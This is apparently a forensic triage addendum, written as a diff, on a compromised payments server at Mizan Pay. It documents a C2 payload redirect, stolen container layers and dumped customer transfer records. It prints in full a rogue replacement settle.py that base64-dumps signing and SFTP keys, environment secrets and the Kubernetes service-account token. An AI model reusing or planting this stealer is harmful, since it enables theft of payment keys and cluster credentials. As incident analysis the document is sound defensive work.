@@ -1,0 +1,74 @@
+# lnx01 attacker-workspace stragglers — Phase 9.1 addendum
+# Source: Forensics Triage/extracted/Mizan-lnx01-triage-20261207/lnx01/[root]/tmp/
+
+## artex/ — C2 payload download artefacts (EXACT server response)
+### artex/h  (HTTP response headers captured by the actor's fetcher)
+HTTP/1.1 308 Permanent Redirect
+location: https://37.27.52.19/lib.tgz
+server: Caddy
+date: Sun, 06 Dec 2026 20:29:23 GMT
+content-length: 0
+
+### artex/st  (status marker)
+done:0
+### artex/dl.log  (bytes: 0)
+### artex/x  (bytes: 0)
+
+## img/ vs hj/ — original settlement engine vs rogue hijack layer
+### img/app/settle.py (ORIGINAL — writes to \\fs01\Treasury\Settlements, reads /keys/payment_signing.pem, /keys/bank_sftp_ed25519)
+"""Mizan Pay settlement engine (mizan-core cluster, CronJob payments/settlement-engine).
+
+Every run: take up to 50 completed, unsettled transfers, write a settlement batch CSV plus its signature to
+\\\\fs01\\Treasury\\Settlements as MIZAN\\svc_settle, mark the transfers settled. The bank SFTP upload is disabled
+(UAT): the key and host are configured but never used.
+
+Env: DATABASE_URL, SMB_DOMAIN, SMB_USER, SMB_PASSWORD, SMB_SHARE (from Secret settlement-ad),
+     BANK_SFTP_HOST, BANK_SFTP_USER; files /keys/bank_sftp_ed25519, /keys/payment_signing.pem (Secret settlement-bank).
+### hj/app/settle.py (ROGUE layer — key/env/SA-token stealer; 457 bytes)
+import os,base64
+print("HIJACK-MARKER-v2")
+for f in sorted(os.listdir('/keys')):
+    p=os.path.join('/keys',f)
+    if os.path.isfile(p):
+        print("KEY",f,base64.b64encode(open(p,'rb').read()).decode())
+print("ENV",base64.b64encode(repr(os.environ).encode()).decode())
+try:
+    print("TOKEN",base64.b64encode(open('/var/run/secrets/kubernetes.io/serviceaccount/token','rb').read()).decode())
+except Exception as e:
+    print("TOKENERR",e)
+print("DONE")
+
+## reg1/app/kyc.py (KYC module source, 5813 bytes) — head
+"""Mizan Pay KYC document service (mizan-core cluster, namespace kyc).
+
+    python kyc.py            serve /srv/kyc on :8080 (X-Api-Key), NodePort-less: called by mizanpay-api only
+    python kyc.py seed       write the KYC set for every customer in /seed/customers.csv into /srv/kyc (idempotent)
+
+Same customers as web01's customers_export_2026-11-30.csv.
+"""
+import csv
+import json
+import os
+import random
+import sys
+
+## reg3/ — stolen container image layers
+a5.tgz: 8835750 bytes (gzip, orig ~22.8 MB)  <- stolen image layer
+a6.tgz: 2868 bytes (gzip, orig 8704 B)
+reg2/z.bin: 2868 bytes (gzip, orig 8704 B)
+reg4/s6.tgz: 1550 bytes
+
+## Data-theft dumps
+v2t / v2t2 (9167 B each) — JSON transfer records (customer_id/corridor/amount), sample:
+[{"transfer_id": "TRF-2026-001031", "customer_id": "CUS-100266", "corridor": "ARE-EGY", "send_amount_aed": "1351.56", "status": "COMPLETED", "created_at": "2026-11-28 23:23:00+00:00"}, {"transfer_id": "TRF-2026-000728", "customer_id": "CUS-101302", "corridor": "ARE-BGD", "send_amount_aed": "5432.41"
+artx_all.txt (202018 B, 1311 lines) — registry image file-content dump (app/app.py, app/settle.py) — see lnx01_db_staging_and_exfil.txt
+bank_settlement-engine-29943135-dck9n.txt — settlement-engine pod log: batch_written to \\fs01\Treasury\Settlements, bank_upload_skipped (UAT)
+rpc error: code = NotFound desc = failed to exec in container: failed to create exec "7b7bccf0c845113694fa2ad3d958faf02dae1950ee28abc339c624ae0ced25b7": task 50a6aece709ffacfaa4ddd2be445421ae36fd718cdeff45e9e1c58ceb68e082e not found{"event": "batch_written", "batch": "SETTLE-20261206-2015", "transfers": 0, "total_aed": 0, "share": "\\\\fs01.corp.mizanchain.com\\Treasury\\Settlements", "ts": "2026-12-06T20:15:01Z", "svc": "settlement-engine"}
+{"event": "bank_upload_skipped", "reason": "UAT mode", "host": "sftp.bank099.example", "ts": "2026-12-06T20:15:01Z", "svc": "settlement-engine"}
+
+## Velociraptor network captures (triage artefacts, not attacker)
+total 1180
+drwx------  2 root root   4096 Dec  7 07:09 .
+drwx------ 14 root root   4096 Dec  7 07:09 ..
+-r--------  1 root root 196632 Dec  7 07:09 85c335db-9c70-4d34-b4be-acd1600abf70.cap
+-r--------  1 root root 997888 Dec  7 07:09 f922e760-0147-4c91-81bb-61c727a46155.cap
